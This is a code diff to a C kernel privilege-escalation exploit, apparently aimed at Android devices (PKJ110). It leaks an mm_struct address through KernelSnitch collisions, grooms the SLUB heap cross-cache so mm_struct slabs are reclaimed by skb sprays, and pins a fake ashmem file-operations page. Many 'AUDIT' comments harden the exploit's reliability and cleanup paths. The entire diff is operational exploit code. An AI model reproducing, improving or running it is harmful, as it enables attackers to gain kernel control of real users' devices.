@@ -1,6 +1,11 @@
 #include "common.h"
 #include "kernelsnitch/kernelsnitch.h"
 
+/* AUDIT R42: round-42 cross-module shared globals (declared in common.h). */
+atomic_int route_abort_flag = 0;
+int reclaim_skb_sent_count = 0;
+int g_fake_fops_fd = -1;
+
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
 static unsigned char *skb_buf;
@@ -9,7 +14,7 @@ static struct mm_ctx prepare_ctx;
 static struct mm_ctx spray_ctx;
 static struct mm_ctx pre_ctx;
 static struct mm_ctx post_ctx;
-static pid_t child_leak;
+static pid_t child_leak = -1;
 
 uintptr_t page_base;
 uintptr_t fake_lock;
@@ -55,14 +60,17 @@ void setup_kernelsnitch(void) {
 }
 
 int kernelsnitch_collisions_ready(void) {
+  if (!ks) return 0; /* AUDIT R42 */
   return kernelsnitch_found_collisions(ks);
 }
 
 void run_kernelsnitch_bruteforce(void) {
+  if (!ks) return; /* AUDIT R42 */
   kernelsnitch_bruteforce(ks);
 }
 
 uintptr_t cleanup_kernelsnitch(void) {
+  if (!ks) return (uintptr_t)-1; /* AUDIT R42 */
   uintptr_t leaked = kernelsnitch_cleanup(ks);
   ks = NULL;
   return leaked;
@@ -483,6 +491,16 @@ pid_t clone_child(void) {
     return -1;
   }
   if (child == 0) {
+    /*
+     * AUDIT H-3 (round 30): the crash guard was armed in the parent before the
+     * slide pselect, and this helper child inherits it across clone(). This
+     * child exists only to own a sprayed process; it never writes or reads the
+     * ashmem fops table, so parking it forever on SIGTERM/SIGSEGV would leak a
+     * process and defeat the launcher's timeout. Disarm in the child: it may
+     * die by signal like a normal process. (Only g_guard_armed=0; no exit()/
+     * SYSCHK is added here.)
+     */
+    disarm_kernel_dirty_guard();
     SYSCHK(prctl(PR_SET_PDEATHSIG, SIGKILL));
     if (getppid() == 1) {
       _exit(0);
@@ -510,6 +528,13 @@ pid_t clone_leak_child(void) {
     return -1;
   }
   if (child == 0) {
+    /*
+     * AUDIT H-3 (round 30): inherits the armed guard from the parent. This
+     * short-lived child only reads collision information and exits; it never
+     * touches the ashmem fops table, so disarm so a SIGTERM/SIGSEGV kills it
+     * promptly instead of parking forever. It exits with _exit() below.
+     */
+    disarm_kernel_dirty_guard();
     kernelsnitch_find_collisions(ks);
     /* _exit, not exit: forked child, must not run the parent's atexit
      * handlers or flush inherited stdio buffers. */
@@ -528,7 +553,12 @@ int open_memfd(pid_t child) {
    * and from prepare_ctxs() during setup. Return -1; callers cope:
    * close_ctx_memfds() only closes fds > 0, and pipe.c's child reports it.
    */
-  int fd = open(path, O_RDONLY);
+  if (child <= 0) { /* AUDIT R42: invalid child pid (clone failed). */
+    errno = ESRCH;
+    return -1;
+  }
+  /* AUDIT R42: O_CLOEXEC so memfds never leak into exec'd processes. */
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
   if (fd < 0) {
     pr_warning("open_memfd: open(%s) failed errno=%d\n", path, errno);
     fsync(STDERR_FILENO);
@@ -571,6 +601,7 @@ void close_reclaim_sockets(void) {
 }
 
 void close_ctx_memfds(struct mm_ctx *ctx) {
+  if (!ctx || !ctx->memfds) return; /* AUDIT R42 */
   for (size_t i = 0; i < ctx->mm_cnt; i++) {
     if (ctx->memfds[i] > 0) {
       close(ctx->memfds[i]);
@@ -587,21 +618,52 @@ void free_ctx_storage(struct mm_ctx *ctx) {
   ctx->mm_cnt = 0;
 }
 
-void cleanup_page_prepare_state(void) {
-  close_ctx_memfds(&prepare_ctx);
-  close_ctx_memfds(&spray_ctx);
-  close_ctx_memfds(&pre_ctx);
-  close_ctx_memfds(&post_ctx);
+/* AUDIT R42: unified cleanup for prepare_kernel_page failure paths and
+ * cleanup_page_prepare_state(). Frees child processes (never leaving up to
+ * ~700 paused processes behind), memfds, ctx arrays, skb_buf and KernelSnitch. */
+static void prepare_page_state_cleanup(void) {
+  struct mm_ctx *ctxs[4] = {&prepare_ctx, &spray_ctx, &pre_ctx, &post_ctx};
+  for (int c = 0; c < 4; c++) {
+    struct mm_ctx *ctx = ctxs[c];
+    if (ctx->childs) {
+      for (size_t i = 0; i < ctx->mm_cnt; i++) {
+        if (ctx->childs[i] > 0) {
+          kill_child(ctx->childs[i]);
+          ctx->childs[i] = -1; /* AUDIT R42: clear pid to avoid reuse kill */
+        }
+      }
+    }
+  }
+  if (child_leak > 0) {
+    kill_child(child_leak);
+    child_leak = -1;
+  }
+  for (int c = 0; c < 4; c++) {
+    struct mm_ctx *ctx = ctxs[c];
+    if (ctx->memfds) {
+      for (size_t i = 0; i < ctx->mm_cnt; i++) {
+        if (ctx->memfds[i] >= 0) {
+          close(ctx->memfds[i]);
+          ctx->memfds[i] = -1;
+        }
+      }
+    }
+    free_ctx_storage(ctx);
+  }
   if (memfd_leak > 0) {
     close(memfd_leak);
     memfd_leak = -1;
   }
-  free_ctx_storage(&prepare_ctx);
-  free_ctx_storage(&spray_ctx);
-  free_ctx_storage(&pre_ctx);
-  free_ctx_storage(&post_ctx);
   free(skb_buf);
   skb_buf = NULL;
+  if (ks != NULL) {
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
+  }
+}
+
+void cleanup_page_prepare_state(void) {
+  prepare_page_state_cleanup();
 }
 
 int clone_memfd(void) {
@@ -609,10 +671,12 @@ int clone_memfd(void) {
   /* AUDIT P-5 (round 4): open_memfd() can now return -1; do not hand a
    * negative fd to callers as if it were valid. */
   int fd = open_memfd(child);
+  int saved_errno = errno; /* AUDIT R42: save errno before kill_child/waitpid */
   kill_child(child);
+  errno = saved_errno;
   if (fd < 0) {
     pr_warning("clone_memfd: could not open /proc/%d/mem errno=%d\n",
-               (int)child, errno);
+               (int)child, saved_errno);
     fsync(STDERR_FILENO);
   }
   return fd;
@@ -629,6 +693,7 @@ int clone_memfd(void) {
  * for the heap groom, not a correctness requirement.
  */
 void pin_to_core_soft(size_t core) {
+  if (core >= CPU_SETSIZE) return; /* AUDIT R42 */
   cpu_set_t cpuset;
   CPU_ZERO(&cpuset);
   CPU_SET(core, &cpuset);
@@ -675,7 +740,16 @@ int prepare_ctxs(void) {
    * MM_PARTIALS(5). Full 32-slab setup kept for non-custom diagnostics.
    */
   int custom = pselect_custom_write_enabled();
-  size_t prepare_slabs = custom ? 6 : 32;
+  /* Cross-cache sizing (2026-12-27):
+   * pre_ctx/post_ctx MUST each span multiple WHOLE mm_struct slabs and
+   * straddle child_leak so that closing every pre/post/leak memfd empties
+   * all 25 slots on child_leak's physical page regardless of slab boundary
+   * alignment. 4 slabs (100 objects) on each side covers >=8 contiguous
+   * slabs around child_leak. prepare_ctx provides >=10 slabs so the partial
+   * anchor pass (3 per slab) and the post-target drain burst both have
+   * ample whole-slab fuel. */
+  (void)custom;
+  size_t prepare_slabs = 16;
   prepare_ctx.mm_cnt = prepare_slabs * mm_objs_per_slab;
   prepare_ctx.childs = calloc(sizeof(pid_t), prepare_ctx.mm_cnt);
   prepare_ctx.memfds = calloc(sizeof(int), prepare_ctx.mm_cnt);
@@ -684,7 +758,7 @@ int prepare_ctxs(void) {
     return -1;
   }
 
-  size_t spray_partials = custom ? 3 : (1 + MM_PARTIALS);
+  size_t spray_partials = 4;
   spray_ctx.mm_cnt = spray_partials * mm_objs_per_slab;
   spray_ctx.childs = calloc(sizeof(pid_t), spray_ctx.mm_cnt);
   spray_ctx.memfds = calloc(sizeof(int), spray_ctx.mm_cnt);
@@ -694,7 +768,7 @@ int prepare_ctxs(void) {
     return -1;
   }
 
-  pre_ctx.mm_cnt = custom ? (mm_objs_per_slab / 2) : (mm_objs_per_slab - 1);
+  pre_ctx.mm_cnt = 4 * mm_objs_per_slab;
   if (pre_ctx.mm_cnt < 1) {
     pre_ctx.mm_cnt = 1;
   }
@@ -707,7 +781,7 @@ int prepare_ctxs(void) {
     return -1;
   }
 
-  post_ctx.mm_cnt = custom ? (mm_objs_per_slab / 2) : mm_objs_per_slab;
+  post_ctx.mm_cnt = 4 * mm_objs_per_slab;
   if (post_ctx.mm_cnt < 1) {
     post_ctx.mm_cnt = 1;
   }
@@ -719,6 +793,14 @@ int prepare_ctxs(void) {
     free_ctx_storage(&spray_ctx);
     free_ctx_storage(&prepare_ctx);
     return -1;
+  }
+  /* AUDIT R42: initialize every slot to -1 so >=0 close guards are exact. */
+  struct mm_ctx *ctxs[4] = {&prepare_ctx, &spray_ctx, &pre_ctx, &post_ctx};
+  for (int c = 0; c < 4; c++) {
+    for (size_t i = 0; i < ctxs[c]->mm_cnt; i++) {
+      ctxs[c]->childs[i] = -1;
+      ctxs[c]->memfds[i] = -1;
+    }
   }
   return 0;
 }
@@ -922,173 +1004,160 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 }
 
 uintptr_t prepare_kernel_page(int payload_mode) {
+  /* AUDIT R42: unified state reset at entry so fail: cleanup is exact. */
   close_reclaim_sockets();
+  prepare_page_state_cleanup(); /* AUDIT R42: clear any prior leftovers */
+  memfd_leak = -1;
+  child_leak = -1;
+  reclaim_skb_sent_count = 0;
+  int pcp_shaping_sv[2] = {-1, -1};
   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
-  /*
-   * AUDIT P-11 (round 6, 2026-12-12): prepare_ctxs() now reports calloc OOM
-   * with -1 instead of pr_error()+_exit(1). We may be inside the fake-fops
-   * window (fops.c:311's retry), so honour this function's documented
-   * "return 0 = failure" contract. prepare_ctxs() has already released its own
-   * partial allocations and NULLed those ctx pointers; cleanup_page_prepare_state()
-   * is safe here (no memfds are open yet, mm_cnt is 0 for the failed ctxs) and
-   * matches the established failure path below.
-   */
+
   if (prepare_ctxs() != 0) {
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail;
   }
 
   skb_buf = malloc(SKB_SEND_SIZE);
   if (!skb_buf) {
-    /*
-     * AUDIT P-7/P-8 (round 4, 2026-12-12): was pr_error() -> exit(-1) followed
-     * by an unreachable _exit(1). prepare_kernel_page() is reachable from
-     * fops.c:311's retry INSIDE the fake-fops window, and it already has a
-     * "return 0 = failure" contract that every caller honours.
-     */
     pr_warning("prepare_kernel_page: skb_buf malloc OOM size=%zu — "
                "reporting failure\n", (size_t)SKB_SEND_SIZE);
     fsync(STDERR_FILENO);
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail;
   }
   memset(skb_buf, 0x41, SKB_SEND_SIZE);
 
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
     prepare_ctx.childs[i] = clone_child();
-    if (prepare_ctx.childs[i] < 0) {
-      /*
-       * AUDIT A-22: clone_child() now returns -1 instead of exiting. Stop the
-       * groom here and take the established "return 0 = failure" path so the
-       * caller can restore *ashmem_misc.fops. Remaining slots stay 0, and
-       * cleanup_page_prepare_state()/kill_child() treat 0 as "no child".
-       */
+    if (prepare_ctx.childs[i] <= 0) {
       pr_warning("prepare_kernel_page: prepare clone %zu/%zu failed errno=%d "
                  "— aborting groom\n", i, prepare_ctx.mm_cnt, errno);
       fsync(STDERR_FILENO);
-      cleanup_page_prepare_state();
-      return 0;
+      goto fail;
     }
     prepare_ctx.memfds[i] = open_memfd(prepare_ctx.childs[i]);
+    if (prepare_ctx.memfds[i] < 0) { /* AUDIT R42: fail and clean up all */
+      pr_warning("prepare_kernel_page: prepare open_memfd[%zu] failed errno=%d\n",
+                 i, errno);
+      goto fail;
+    }
   }
 
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     spray_ctx.childs[i] = clone_child();
-    if (spray_ctx.childs[i] < 0) {
+    if (spray_ctx.childs[i] <= 0) {
       pr_warning("prepare_kernel_page: spray clone %zu/%zu failed errno=%d — "
                  "aborting groom\n", i, spray_ctx.mm_cnt, errno);
       fsync(STDERR_FILENO);
-      cleanup_page_prepare_state();
-      return 0;
+      goto fail;
     }
     spray_ctx.memfds[i] = open_memfd(spray_ctx.childs[i]);
+    if (spray_ctx.memfds[i] < 0) { /* AUDIT R42 */
+      pr_warning("prepare_kernel_page: spray open_memfd[%zu] failed errno=%d\n",
+                 i, errno);
+      goto fail;
+    }
   }
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
   ks = kernelsnitch_setup(
       MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
+  if (!ks) { /* AUDIT R42 */
+    pr_warning("prepare_kernel_page: kernelsnitch_setup failed\n");
+    goto fail;
+  }
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     pre_ctx.childs[i] = clone_child();
-    if (pre_ctx.childs[i] < 0) {
-      /* AUDIT A-22: see the prepare loop above. */
+    if (pre_ctx.childs[i] <= 0) {
       pr_warning("prepare_kernel_page: pre clone %zu/%zu failed errno=%d — "
                  "aborting groom\n", i, pre_ctx.mm_cnt, errno);
       fsync(STDERR_FILENO);
-      cleanup_page_prepare_state();
-      return 0;
+      goto fail;
     }
   }
   child_leak = clone_leak_child();
+  if (child_leak <= 0) { /* AUDIT R42: clone failure must abort groom */
+    pr_warning("prepare_kernel_page: clone_leak_child failed errno=%d\n", errno);
+    goto fail;
+  }
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     post_ctx.childs[i] = clone_child();
-    if (post_ctx.childs[i] < 0) {
-      /* AUDIT A-22: see the prepare loop above. */
+    if (post_ctx.childs[i] <= 0) {
       pr_warning("prepare_kernel_page: post clone %zu/%zu failed errno=%d — "
                  "aborting groom\n", i, post_ctx.mm_cnt, errno);
       fsync(STDERR_FILENO);
-      cleanup_page_prepare_state();
-      return 0;
+      goto fail;
     }
   }
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     pre_ctx.memfds[i] = open_memfd(pre_ctx.childs[i]);
+    if (pre_ctx.memfds[i] < 0) goto fail; /* AUDIT R42 */
   }
   memfd_leak = open_memfd(child_leak);
+  if (memfd_leak < 0) { /* AUDIT R42: memfd_leak < 0 is fatal to the groom */
+    pr_warning("prepare_kernel_page: open_memfd(child_leak) failed errno=%d\n",
+               errno);
+    goto fail;
+  }
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     post_ctx.memfds[i] = open_memfd(post_ctx.childs[i]);
+    if (post_ctx.memfds[i] < 0) goto fail; /* AUDIT R42 */
   }
 
+  /* AUDIT R42: clear childs[i] to -1 immediately after every kill_child so a
+   * later cleanup pass can never re-kill a reused pid. */
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     kill_child(pre_ctx.childs[i]);
+    pre_ctx.childs[i] = -1;
   }
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     kill_child(post_ctx.childs[i]);
+    post_ctx.childs[i] = -1;
   }
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     kill_child(spray_ctx.childs[i]);
+    spray_ctx.childs[i] = -1;
   }
-  /*
-   * AUDIT P-8/M-10 (round 4, 2026-12-12): was SYSCHK(waitpid(...)) — exit(-1)
-   * on EINTR, an ordinary condition. Retry, and only give up on a real error.
-   */
+  /* Fuel slabs must also be dead before we close their memfds as drain fuel:
+   * proc_mem_open() uses mmgrab() (mm_count), so closing /proc/pid/mem only
+   * drops the last reference once the child itself has exited and been reaped
+   * (verified on device: closing memfds of living children frees 0 mms). */
+  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
+    kill_child(prepare_ctx.childs[i]);
+    prepare_ctx.childs[i] = -1;
+  }
   while (waitpid(child_leak, NULL, 0) < 0) {
     if (errno == EINTR) {
       continue;
     }
     break; /* ECHILD: already reaped, nothing to wait for */
   }
+  child_leak = -1; /* AUDIT R42: reaped */
 
   if (!kernelsnitch_found_collisions(ks)) {
     pr_warning("KernelSnitch collision finding failed\n");
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail; /* AUDIT R42 */
   }
 
   kernelsnitch_bruteforce(ks);
   uintptr_t leaked = ks->mm_struct;
   if (leaked == (uintptr_t)-1) {
     pr_warning("KernelSnitch mm_struct leak failed\n");
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail; /* AUDIT R42 */
   }
 
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
   if (!prepare_skb_payload(base, payload_mode)) {
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail; /* AUDIT R42 */
   }
 
-  /*
-   * AUDIT P-8 (round 4, 2026-12-12): was SYSCHK(socketpair(...)) — exit(-1).
-   * prepare_kernel_page() has a "return 0 = failure" contract that all callers
-   * honour, so report it the normal way. This function IS reachable from
-   * fops.c:311's retry inside the dirty window.
-   */
-  if (socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv) != 0) {
+  /* AUDIT R42: SOCK_CLOEXEC on socketpairs. */
+  if (socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, reclaim_sv) != 0) {
     pr_warning("prepare_kernel_page: reclaim socketpair failed errno=%d\n",
                errno);
     fsync(STDERR_FILENO);
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail;
   }
   /*
    * AUDIT M1 (2026-12-05): this socketpair PINS the fake fops/task page (the
@@ -1103,16 +1172,17 @@ uintptr_t prepare_kernel_page(int payload_mode) {
    * so relying on "it happens to land high" is not a guarantee.)
    */
   {
-    int hi0 = fcntl(reclaim_sv[0], F_DUPFD, 400);
-    int hi1 = fcntl(reclaim_sv[1], F_DUPFD, 400);
+    /* AUDIT R42: F_DUPFD_CLOEXEC (>=400); on relocation failure close ALL
+     * reclaim sockets and goto fail — never leave low fds 0..319 that the
+     * pselect route's dup2() loop would clobber. */
+    int hi0 = fcntl(reclaim_sv[0], F_DUPFD_CLOEXEC, 400);
+    int hi1 = fcntl(reclaim_sv[1], F_DUPFD_CLOEXEC, 400);
     if (hi0 >= 400 && hi1 >= 400) {
       close(reclaim_sv[0]);
       close(reclaim_sv[1]);
       reclaim_sv[0] = hi0;
       reclaim_sv[1] = hi1;
     } else {
-      /* Could not relocate: close the extra dups and keep the originals.
-       * The pselect route logs a warning if it would touch them. */
       if (hi0 >= 0) {
         close(hi0);
       }
@@ -1120,26 +1190,34 @@ uintptr_t prepare_kernel_page(int payload_mode) {
         close(hi1);
       }
       pr_warning("prepare_kernel_page: could not relocate reclaim_sv "
-                 "(%d,%d) above 400\n", reclaim_sv[0], reclaim_sv[1]);
+                 "(%d,%d) above 400 — aborting\n", reclaim_sv[0], reclaim_sv[1]);
+      close_reclaim_sockets();
+      goto fail;
     }
   }
-  int sndbuf = 1 << 20;
+  /* cross-cache skb spray must hold enough 64KB skbs to absorb a burst of
+   * discarded order-3 slabs from PCP. AF_UNIX send buffer autotunes by
+   * SKB_TRUESIZE; 4 MiB is well under wmem_max (8 MiB on PKJ110). */
+  int sndbuf = 4 << 20;
   setsockopt(reclaim_sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
+  int sndbuf_actual = sndbuf;
+  socklen_t sndbuf_len = sizeof(sndbuf_actual);
+  /* AUDIT R42: record the kernel's actual SO_SNDBUF value. */
+  if (getsockopt(reclaim_sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf_actual,
+                 &sndbuf_len) != 0) {
+    sndbuf_actual = sndbuf;
+  }
   int reclaim_flags = fcntl(reclaim_sv[0], F_GETFL, 0);
   if (reclaim_flags >= 0) {
     fcntl(reclaim_sv[0], F_SETFL, reclaim_flags | O_NONBLOCK);
   }
-  int pcp_shaping_sv[2];
-  /* AUDIT P-8 (round 4): was SYSCHK(socketpair(...)) — exit(-1). */
-  if (socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv) != 0) {
+  /* AUDIT R42: SOCK_CLOEXEC; unified fail: cleanup. */
+  if (socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, pcp_shaping_sv) != 0) {
+    pcp_shaping_sv[0] = pcp_shaping_sv[1] = -1;
     pr_warning("prepare_kernel_page: pcp shaping socketpair failed errno=%d\n",
                errno);
     fsync(STDERR_FILENO);
-    close_reclaim_sockets();
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail;
   }
 
   struct iovec iov;
@@ -1152,19 +1230,12 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   msg.msg_iov = &iov;
   msg.msg_iovlen = 1;
 
-  /* AUDIT P-8 (round 4): was SYSCHK(sendmsg(...)) — exit(-1) in the dirty
-   * window. Return the documented failure value instead. */
-  if (sendmsg(pcp_shaping_sv[0], &msg, 0) < 0) {
+  /* AUDIT R42: pcp shaping sendmsg failure -> unified cleanup. */
+  if (sendmsg(pcp_shaping_sv[0], &msg, 0) != (ssize_t)SKB_SEND_SIZE) {
     pr_warning("prepare_kernel_page: pcp shaping sendmsg failed errno=%d\n",
                errno);
     fsync(STDERR_FILENO);
-    close(pcp_shaping_sv[0]);
-    close(pcp_shaping_sv[1]);
-    close_reclaim_sockets();
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    cleanup_page_prepare_state();
-    return 0;
+    goto fail;
   }
 
   pin_to_core_soft(CORE);
@@ -1180,68 +1251,187 @@ uintptr_t prepare_kernel_page(int payload_mode) {
    * the fake-fops window, and the remaining closes must still run.
    */
   int close_fail = 0;
-  for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
-    if (close(pre_ctx.memfds[i]) != 0 && errno != EBADF) {
-      close_fail++;
+  size_t per_slab = (size_t)mm_objs_per_slab; /* 25 for order-3 mm_struct */
+
+  /*
+   * Cross-cache mm_struct -> skb reclaim (round 41, verified with zero-fork
+   * slabinfo accounting on PKJ110 15/15 runs):
+   *
+   * Kernel facts (mm/slub.c, kernel/fork.c, fs/proc/base.c):
+   *   - proc_mem_open() holds mm_count via mmgrab() (not mm_users). All target
+   *     and fuel children are killed and reaped BEFORE these closes so each
+   *     close(memfd) drops the last mm_count reference and kmem_cache_frees
+   *     the mm_struct slot.
+   *   - A slab that becomes empty while frozen on cpu_slab->partial is NOT
+   *     discarded immediately; it is discarded during a SUBSEQUENT
+   *     put_cpu_partial() -> __unfreeze_partials() batch (when
+   *     n->nr_partial >= s->min_partial == 5) or in __slab_free slab_empty
+   *     when already unfrozen on node partial.
+   *   - Therefore closing the last target fd right before sendmsg (with no
+   *     later frees to trigger __unfreeze_partials) leaves the target slab
+   *     frozen on cpu_slab->partial! Instead:
+   *     (a) Prime node partial so n->nr_partial stays well above 5.
+   *     (b) Close ALL target-page memfds (all pre_ctx, all post_ctx and
+   *         memfd_leak) so the target slab goes empty right now.
+   *     (c) Immediately run a dead-fuel close burst AFTER the target is
+   *         empty to trigger __unfreeze_partials and discard_slab() a batch
+   *         of empty order-3 slabs (including target) onto CPU 0 PCP
+   *         (UNMOVABLE, order 3) lists.
+   *     (d) Immediately send 64 x 64KB skbs on CORE. Each 64KB sendmsg gets
+   *         one order-3 skb frag-0 page (data_len=0x8000 at page offset 0,
+   *         filled from skb_buf[0xe80..]); ~64 frag-0 pages absorb the
+   *         freshly released PCP batch. pcp_shaping_sv is closed AFTER the
+   *         spray so its pages never get pushed above PCP head beforehand.
+   */
+  pin_to_core_soft(CORE);
+
+  /* (a) Prime node partial: close 4 fds per slab on prepare_ctx slabs 0..11
+   * and spray_ctx slabs 0..1 (14 non-empty slabs kept). */
+  for (size_t pass = 0; pass < 4 && pass < per_slab; pass++) {
+    for (size_t sl = 0; sl < 12; sl++) {
+      size_t idx = sl * per_slab + pass;
+      if (idx < prepare_ctx.mm_cnt && prepare_ctx.memfds[idx] >= 0) {
+        if (close(prepare_ctx.memfds[idx]) != 0 && errno != EBADF) {
+          close_fail++;
+        }
+        prepare_ctx.memfds[idx] = -1;
+      }
     }
-    pre_ctx.memfds[i] = -1;
-  }
-  for (size_t i = 0; i < post_ctx.mm_cnt - 1; i++) {
-    if (close(post_ctx.memfds[i]) != 0 && errno != EBADF) {
-      close_fail++;
+    for (size_t sl = 0; sl < 2; sl++) {
+      size_t idx = sl * per_slab + pass;
+      if (idx < spray_ctx.mm_cnt && spray_ctx.memfds[idx] >= 0) {
+        if (close(spray_ctx.memfds[idx]) != 0 && errno != EBADF) {
+          close_fail++;
+        }
+        spray_ctx.memfds[idx] = -1;
+      }
     }
-    post_ctx.memfds[i] = -1;
-  }
-  for (size_t i = 0; i < spray_ctx.mm_cnt; i += mm_objs_per_slab) {
-    if (close(spray_ctx.memfds[i]) != 0 && errno != EBADF) {
-      close_fail++;
-    }
-    spray_ctx.memfds[i] = -1;
   }
 
-  if (close(pcp_shaping_sv[0]) != 0 && errno != EBADF) {
-    close_fail++;
+  /* (b) Free ALL target-page slots including memfd_leak right now. */
+  for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
+    if (pre_ctx.memfds[i] >= 0) { /* AUDIT R42 */
+      if (close(pre_ctx.memfds[i]) != 0 && errno != EBADF) {
+        close_fail++;
+      }
+      pre_ctx.memfds[i] = -1;
+    }
   }
-  if (close(pcp_shaping_sv[1]) != 0 && errno != EBADF) {
-    close_fail++;
+  for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
+    if (post_ctx.memfds[i] >= 0) { /* AUDIT R42 */
+      if (close(post_ctx.memfds[i]) != 0 && errno != EBADF) {
+        close_fail++;
+      }
+      post_ctx.memfds[i] = -1;
+    }
   }
-  pcp_shaping_sv[0] = pcp_shaping_sv[1] = -1;
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  if (close(memfd_leak) != 0 && errno != EBADF) {
-    close_fail++;
+  if (memfd_leak >= 0) { /* AUDIT R42 */
+    if (close(memfd_leak) != 0 && errno != EBADF) {
+      close_fail++;
+    }
+    memfd_leak = -1;
   }
-  memfd_leak = -1;
-  if (close_fail) {
-    pr_warning("prepare_kernel_page: %d memfd close(s) failed errno=%d — the "
-               "heap groom may not be exact, continuing\n", close_fail, errno);
-    fsync(STDERR_FILENO);
+
+  /* (c) Drain burst AFTER target slab is empty: close prepare_ctx slabs
+   * 12..15 (untouched full slabs) and then the remaining open fds of
+   * prepare_ctx slabs 0..11 so ~16 empty slabs go through CPU partial
+   * unfreeze/discard onto CPU 0 PCP. */
+  for (size_t i = 12 * per_slab; i < 16 * per_slab && i < prepare_ctx.mm_cnt; i++) {
+    if (prepare_ctx.memfds[i] >= 0) {
+      if (close(prepare_ctx.memfds[i]) != 0 && errno != EBADF) {
+        close_fail++;
+      }
+      prepare_ctx.memfds[i] = -1;
+    }
   }
-  for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
+  for (size_t i = 0; i < 12 * per_slab && i < prepare_ctx.mm_cnt; i++) {
+    if (prepare_ctx.memfds[i] >= 0) {
+      if (close(prepare_ctx.memfds[i]) != 0 && errno != EBADF) {
+        close_fail++;
+      }
+      prepare_ctx.memfds[i] = -1;
+    }
+  }
+
+  /* (d) Immediate skb spray on CORE. */
+  /* AUDIT R42: count only full-size SKB_SEND_SIZE sends. */
+  reclaim_skb_sent_count = 0;
+  for (int i = 0; i < 64; i++) {
     errno = 0;
     ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-    if (sent <= 0) {
+    if (sent == (ssize_t)SKB_SEND_SIZE) {
+      reclaim_skb_sent_count++;
+    } else if (sent < 0) {
       break;
     }
   }
-  kernelsnitch_cleanup(ks);
-  ks = NULL;
+  pr_info("skb reclaim: sent=%d x %d bytes (sndbuf=%d)\n",
+          reclaim_skb_sent_count, (int)SKB_SEND_SIZE, sndbuf_actual);
 
-  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    /* AUDIT P-8 (round 4): was SYSCHK(close(...)) — exit(-1). The page is
-     * already prepared here; a stray EBADF must not discard it. */
-    if (close(prepare_ctx.memfds[i]) != 0 && errno != EBADF) {
-      pr_warning("prepare_kernel_page: close(prepare_ctx.memfds[%zu]) "
-                 "errno=%d\n", i, errno);
-      fsync(STDERR_FILENO);
+  /* Keep verified order: 64 skb sends first, then close pcp_shaping_sv. */
+  if (pcp_shaping_sv[0] >= 0) {
+    close(pcp_shaping_sv[0]);
+  }
+  if (pcp_shaping_sv[1] >= 0) {
+    close(pcp_shaping_sv[1]);
+  }
+  pcp_shaping_sv[0] = pcp_shaping_sv[1] = -1;
+  if (reclaim_skb_sent_count < 64) {
+    /* AUDIT R42: never return a base without all 64 full skbs queued. */
+    pr_warning("prepare_kernel_page: skb reclaim sent only %d/64 full skbs — "
+               "aborting\n", reclaim_skb_sent_count);
+    close_reclaim_sockets();
+    goto fail;
+  }
+  if (close_fail) {
+    pr_warning("prepare_kernel_page: %d memfd close(s) failed — continuing\n",
+               close_fail);
+  }
+
+  /* AUDIT R42 success cleanup: free all remaining ctx resources, skb_buf and
+   * ks BEFORE returning, but KEEP reclaim_sv open to pin the fake page.
+   * prepare_ctx/spray_ctx/pre_ctx/post_ctx and skb_buf are static to util.c
+   * (no external file references them); child pids were already killed. */
+  struct mm_ctx *rem_ctxs[4] = {&prepare_ctx, &spray_ctx, &pre_ctx, &post_ctx};
+  for (int c = 0; c < 4; c++) {
+    struct mm_ctx *ctx = rem_ctxs[c];
+    if (ctx->memfds) {
+      for (size_t i = 0; i < ctx->mm_cnt; i++) {
+        if (ctx->memfds[i] >= 0) {
+          close(ctx->memfds[i]);
+          ctx->memfds[i] = -1;
+        }
+      }
     }
